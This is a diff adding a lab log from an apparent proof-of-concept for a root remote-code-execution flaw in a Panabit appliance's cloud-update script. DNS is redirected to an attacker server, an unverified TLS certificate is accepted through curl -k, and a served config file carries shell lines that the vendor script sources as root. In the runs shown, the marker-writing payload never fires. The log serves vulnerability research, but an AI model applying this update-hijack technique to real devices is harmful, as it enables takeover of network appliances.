@@ -1,0 +1,112 @@
+[lab uptime=31.51] --- LAB START ---
+Tue Dec 29 07:50:38 CST 2026
+Linux Panabit 5.4.119 #1 SMP Mon Jan 15 15:13:18 CST 2024 x86_64 GNU/Linux
+cmdline: BOOT_IMAGE=/boot/vmlinuz-5.4.119 root=UUID=115358fe-7afa-4b76-9a54-b5f04e3579b1 ro rootdelay=10 tsc=reliable iommu=off udev.children-max=1 default_hugepagesz=1G hugepagesz=1G hugepagesz=2M net.ifnames=0 irqaffinity=0 isolcpus=1,2,3 nohz_full=1,2,3 rcu_nocbs=1,2,3
+uid=0(root) gid=0(root) groups=0(root)
+PG.conf: RAMDISK= PGPATH=/usr/panabit PGETC=/usr/panaetc DATAPATH=/usr/panalog ADMIN_PORT=eth0
+[lab uptime=31.54] vendor system ready after 0s (cfgload=1)
+[lab uptime=34.54] --- BASELINE (unmodified vendor system) ---
+[vendor script]
+-rwxr-xr-x 1 root root 9366 Dec 29 07:50 /usr/ramdisk/app/webui/bin/system_news_check
+76c9d2ca569f3b11474dfde7e294733c  /usr/ramdisk/app/webui/bin/system_news_check
+[sha256]
+/etc/rc.d/rc3.d/S99zzpoc: line 46: sha256sum: command not found
+[cloud-check conf files]
+total 4
+[system_news_check processes]
+(none running)
+[other cloud clients]
+  762     1 root     /bin/sh /usr/ramdisk/app/webui/bin/check_apupgrade
+  787     1 root     /bin/sh /usr/ramdisk/app/webui/bin/pa_malc_sync
+[hosts]
+
+127.0.0.1 localhost
+::1       localhost ip6-localhost ip6-loopback
+ff02::1   ip6-allnodes
+ff02::2   ip6-allrouters
+
+hosts: files dns
+nameserver 8.8.8.8
+nameserver 114.114.114.114
+[curl used by the vendor script]
+/usr/bin/curl
+curl 7.68.0 (x86_64-pc-linux-gnu) libcurl/7.68.0 OpenSSL/1.1.1w zlib/1.2.11
+[md5 before]
+9afca02f8f148da3c19391e495c1836d  /usr/ramdisk/bin/dpi.so
+2120e5c8a14344aa5a4f82533d9105e3  /usr/ramdisk/bin/dict.so
+9afca02f8f148da3c19391e495c1836d  /usr/panabit/bin/dpi.so
+2120e5c8a14344aa5a4f82533d9105e3  /usr/panabit/bin/dict.so
+[upgrade dir]
+ls: cannot access '/usr/ramdisk/upgrade': No such file or directory
+[marker file]
+ls: cannot access '/tmp/poc_cloud_info_rce.txt': No such file or directory
+ls: cannot access '/usr/panabit/poc_cloud_info_rce_persistent.txt': No such file or directory
+[lab uptime=34.59] --- ATTACKER DNS: download.panabit.com -> attacker server (lab: /etc/hosts entry) ---
+[resolve]
+/etc/rc.d/rc3.d/S99zzpoc: line 58: getent: command not found
+[lab uptime=34.59] --- CONTROL 1: vendor curl WITHOUT -k against the attacker server ---
+http=000
+exit=60 (60 = SSL certificate problem)
+http=000
+[lab uptime=35.60] --- CONTROL 2: same URL with -k (exactly the vendor CURL flags, system_news_check:23) ---
+http=200
+exit=0
+[body returned by the attacker server]
+cloud_file_time=20991231
+cloud_file_md5=pocdeadbeef00000000000000000000
+cloud_dpi_md5=00000000000000000000000000000000
+cloud_news_type=1
+cloud_news_info="lab"
+# ---- attacker-controlled content below; executed as root by `. ${cloud_info}` (system_news_check:158) ----
+echo "$(date '+%F %T') sourced-cloud-info RCE: pid=$$ user=$(id -un) uid=$(id -u) cmdline=$(tr '\0' ' ' </proc/$$/cmdline)" >> /tmp/poc_cloud_info_rce.txt
+id > /usr/panabit/poc_cloud_info_rce_persistent.txt
+[lab uptime=36.65] --- POC A: vendor entry point "system_news_check get_dpi_news" (= ajax_sys_news now_upgrade_check:114) ---
+/usr/ramdisk/app/webui/bin/system_news_check: line 135: /usr/panaetc/web/system_dpi_check.conf: No such file or directory
+exit=1
+[upgrade dir right after the call]
+ls: cannot access '/usr/ramdisk/upgrade/': No such file or directory
+[marker file written by the sourced cloud file]
+cat: /tmp/poc_cloud_info_rce.txt: No such file or directory
+[persistent marker on the application partition]
+cat: /usr/panabit/poc_cloud_info_rce_persistent.txt: No such file or directory
+[system_dpi.info written by the vendor script]
+cat: /usr/ramdisk/tmp/sys_new/system_dpi.info: No such file or directory
+[cloud_dpi.info as fetched]
+cat: /usr/ramdisk/tmp/sys_new/cloud_dpi.info: No such file or directory
+[after ipe_monitor handled 'upgrade_sigdb']
+ls: cannot access '/usr/ramdisk/upgrade/': No such file or directory
+cat: /usr/ramdisk/tmp/dpiupresult: No such file or directory
+[md5 after]
+9afca02f8f148da3c19391e495c1836d  /usr/ramdisk/bin/dpi.so
+2120e5c8a14344aa5a4f82533d9105e3  /usr/ramdisk/bin/dict.so
+9afca02f8f148da3c19391e495c1836d  /usr/panabit/bin/dpi.so
+2120e5c8a14344aa5a4f82533d9105e3  /usr/panabit/bin/dict.so
+[attacker marker inside /usr/panabit/bin/dict.so]
+/etc/rc.d/rc3.d/S99zzpoc: line 80: strings: command not found
+(marker not found)
+[lab uptime=44.68] --- END POC A ---
+[lab uptime=44.68] --- POC B: admin switches the online check on (ajax_sys_news set_dpi_conf:79-83): enable=1, upgrade=0, notice=0 ---
+enable=1
+upgrade=0
+notice=0
+[daemon]
+ 1188     1 root     /bin/sh /usr/ramdisk/app/webui/bin/system_news_check
+cp: cannot stat '/tmp/poc_cloud_info_rce.txt': No such file or directory
+[lab uptime=47.69] waiting 160 s for the first cycle of the vendor daemon (system_news_check:332-358: first run 120 s after start)
+[marker file: payload executed inside the vendor daemon]
+cat: /tmp/poc_cloud_info_rce.txt: No such file or directory
+(no marker)
+[daemon still running]
+(not running)
+[system_dpi.info]
+cat: /usr/ramdisk/tmp/sys_new/system_dpi.info: No such file or directory
+[conf]
+enable=1
+upgrade=0
+notice=0
+[md5 after B]
+9afca02f8f148da3c19391e495c1836d  /usr/ramdisk/bin/dpi.so
+2120e5c8a14344aa5a4f82533d9105e3  /usr/ramdisk/bin/dict.so
+9afca02f8f148da3c19391e495c1836d  /usr/panabit/bin/dpi.so
+2120e5c8a14344aa5a4f82533d9105e3  /usr/panabit/bin/dict.so
+[lab uptime=207.72] --- END POC B ---
